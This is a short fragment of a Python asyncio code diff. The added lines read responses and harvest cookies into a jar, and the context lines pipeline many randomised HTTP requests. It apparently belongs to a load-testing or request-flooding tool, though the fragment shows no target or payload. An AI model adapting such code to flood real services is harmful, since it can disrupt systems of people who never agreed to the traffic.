+                                        timeout=cfg["timeout"] if cfg["read"] else 0.6)
+                                    if data:
+                                        _harvest_cookies(data, jar)
+                                except asyncio.TimeoutError:
+                                    pass
                 else:
                     for _ in range(cfg["pipeline"]):
                         writer.write(build_request(cfg, rnd))
